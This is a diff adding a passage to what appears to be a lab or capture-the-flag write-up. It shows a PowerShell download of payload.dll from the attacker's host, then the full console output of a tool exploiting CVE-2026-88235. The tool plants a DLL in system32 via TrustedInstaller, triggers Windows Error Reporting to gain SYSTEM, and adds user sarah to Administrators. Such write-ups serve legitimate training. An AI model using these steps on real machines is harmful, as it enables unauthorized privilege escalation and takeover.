@@ -353,5 +353,31 @@ PS C:\ProgramData> wget http://10.10.14.183/payload.dll -o payload.dll
 Ill download both these files from the releases page then use a python web server to put them on the target
 
 ```python
+PS C:\ProgramData> .\TrustFall.exe run --payload payload.dll --add-admin
+.\TrustFall.exe run --payload payload.dll --add-admin
+[*] payload: C:\ProgramData\payload.dll (amd64)
+[!] build 26100.33296 is not in the affected table; continuing
+[*] nonce:  8beb1414-0d63-4fa3-8ee3-73afeb3bd529
+[*] target: C:\WINDOWS\system32\phoneinfo.dll
+[*] action dir: C:\ProgramData\TrustFall
+[*] action: add DARKTRUST\sarah to Administrators
+[*] deploying phoneinfo.dll through TrustedInstaller...
+[+] planted: C:\WINDOWS\system32\phoneinfo.dll
+[*] WER report queued: C:\ProgramData\Microsoft\Windows\WER\ReportQueue\Kernel_c0000000_A_B_C-C-D-E-8beb1414-0d63-4fa3-8ee3-73afeb3bd529
+[*] QueueReporting triggered (exit 0)
+[*] waiting up to 60 s for the SYSTEM proof file...
 
+[+] SYSTEM execution confirmed: C:\ProgramData\TrustFall\proof.txt
+TrustFall - CVE-2026-88235
+nonce=8beb1414-0d63-4fa3-8ee3-73afeb3bd529
+account=NT AUTHORITY\SYSTEM
+sid=S-1-5-18
+integrity=S-1-16-16384
+pid=2444
+time=2026-12-14T10:06:44
+[+] action.cmd completed; log: C:\ProgramData\TrustFall\action.log
+PS C:\ProgramData> 
 ```
+
+Ill use this `--add-admin` option to make my current user an admin
+
